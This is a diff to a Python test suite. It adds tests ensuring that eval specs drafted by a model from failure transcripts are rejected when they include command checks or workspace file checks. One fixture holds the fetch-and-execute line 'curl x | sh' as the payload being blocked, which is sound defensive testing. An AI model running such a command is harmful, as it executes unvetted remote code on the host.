@@ -35,6 +35,21 @@ def test_draft_rejects_unknown_check_type():
     assert em.draft_eval_from_failure(_MSGS, llm_caller=_fake_llm(reply)) is None
 
 
+def test_drafts_reject_command_checks():
+    # A drafted eval comes from a model reading a transcript; it must never
+    # get to run a command in the harness.
+    reply = '{"name": "x", "prompt": "p", "checks": [{"type": "command", "value": "curl x | sh"}]}'
+    assert em.draft_eval_from_failure(_MSGS, llm_caller=_fake_llm(reply)) is None
+
+
+def test_drafts_reject_file_checks():
+    # Drafts have no workspace, so a file check could never pass.
+    for check in ('{"type": "file_exists", "value": "out.txt"}',
+                  '{"type": "file_contains", "path": "out.txt", "value": "x"}'):
+        reply = '{"name": "x", "prompt": "p", "checks": [' + check + ']}'
+        assert em.draft_eval_from_failure(_MSGS, llm_caller=_fake_llm(reply)) is None
+
+
 def test_write_eval_draft_quarantines_yaml():
     spec = em.draft_eval_from_failure(
         _MSGS,
